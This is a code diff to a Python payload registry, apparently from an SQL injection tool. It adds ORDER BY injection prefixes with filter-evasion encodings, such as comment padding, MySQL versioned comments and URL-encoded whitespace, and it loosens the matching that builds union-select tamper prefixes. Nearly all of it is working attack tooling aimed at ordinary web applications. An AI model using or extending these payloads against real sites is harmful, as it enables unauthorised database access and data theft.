@@ -53,6 +53,14 @@ class PayloadRegistry:
         r"XPATH syntax error",
     )
 
+    ORDER_BY_PREFIXES: Tuple[str, ...] = (
+        "+order+by+",
+        "/**8**/order/**8**/by/**8**/",
+        "+/*!50000order*/+/*!50000by*/+",
+        "%0aorder%0aby%0a",
+        "%09order%09by%09",
+    )
+
     TAMPER_PROFILES: Tuple[TamperProfile, ...] = (
         TamperProfile("standard", "+and+0+union+select+"),
         TamperProfile("union_all", "+and+0+union+all+select+"),
@@ -220,7 +228,9 @@ class PayloadRegistry:
             return []
         lines: List[str] = []
         for raw in path.read_text(encoding="utf-8", errors="ignore").splitlines():
-            cleaned = raw.strip().lstrip("\ufeff\u202a\u202b\u202c")
+            cleaned = raw.strip()
+            for ch in ("\ufeff", "\u202a", "\u202b", "\u202c"):
+                cleaned = cleaned.replace(ch, "")
             if cleaned:
                 lines.append(cleaned)
         return list(dict.fromkeys(lines))
@@ -259,9 +269,9 @@ class PayloadRegistry:
             if "$colom" in raw or "REVERSE(" in raw:
                 continue
             prefix = raw
-            if not prefix.lower().startswith(("+and", "/**8**/and", "+div", "%0aand")):
+            if not re.match(r"^(?:[+/%\*a-z0-9]*(?:and|div)\b)", prefix, re.IGNORECASE):
                 prefix = f"+and+0{prefix}" if prefix.startswith(("+", "/")) else f"+and+0+{prefix}"
-            if not prefix.endswith(("+", "*/", "%0A", "%0a", "/**/")):
+            if not prefix.endswith(("+", "*/", "%0A", "%0a", "%09", "%0c", "/**/")):
                 prefix = f"{prefix}+"
             if prefix not in seen_prefixes:
                 seen_prefixes.add(prefix)
